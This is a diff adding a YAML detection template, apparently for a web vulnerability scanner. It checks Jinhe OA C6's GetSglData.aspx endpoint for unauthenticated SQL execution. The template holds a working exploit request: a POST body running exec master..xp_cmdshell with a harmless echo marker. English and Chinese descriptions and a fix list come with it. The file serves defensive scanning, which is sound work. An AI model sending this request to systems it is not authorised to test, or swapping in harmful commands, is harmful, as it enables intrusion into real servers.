@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0519
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /c6/Contro/GetSglData.aspx/.ashx
+    Headers: 'Content-Type: text/plain'
+    PostData: exec master..xp_cmdshell 'echo TSSTSS12345'
+    AdditionalParams: ""
+    Remark: 提交 xp_cmdshell echo 标记命令，验证是否未鉴权执行系统命令（需 xp_cmdshell 开启）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: TSSTSS12345
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - aspx
+  - java
+Tech:
+  - jinhe
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金和OA C6 GetSglData.aspx xp_cmdshell 命令执行
+    Description: |-
+      金和 OA C6 的 /c6/Contro/GetSglData.aspx 接口（.ashx 映射）未鉴权且把请求体直接作为
+      SQL 执行（MSSQL）：提交 exec master..xp_cmdshell 'echo <标记>' 即回显命令输出（xp_cmdshell 需开启）。
+      （**命令回显判定**）：响应命中标记串 TSSTSS12345 即判定。已知边界：xp_cmdshell 未开启的
+      实例报错不回显（漏报，但报错本身也说明接口可达）；仅 echo 只读命令，不做变更。
+    Solution: 升级金和 OA 到官方修复版本；GetSglData 接口下线或增加鉴权；关闭 xp_cmdshell；数据库账号最小权限。
+    AffectedProducts: 金和 OA C6（JHSoft）
+  en:
+    Name: Jinhe OA C6 GetSglData.aspx xp_cmdshell Command Execution
+    Description: |-
+      The /c6/Contro/GetSglData.aspx endpoint of Jinhe OA C6 (.ashx mapping) is unauthenticated and
+      executes the request body directly as SQL (MSSQL): submitting exec master..xp_cmdshell 'echo <marker>'
+      echoes command output (xp_cmdshell must be enabled).
+      Judgment basis (**command echo judgment**): the TSSTSS12345 marker in the response confirms it.
+      Known limitations: instances with xp_cmdshell disabled error without echo (miss — though the error itself
+      shows the endpoint is reachable); echo is read-only, no mutation.
+    Solution: Upgrade Jinhe OA to the official fixed version; retire or authenticate GetSglData; disable xp_cmdshell; least-privilege DB accounts.
+    AffectedProducts: Jinhe OA C6 (JHSoft)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
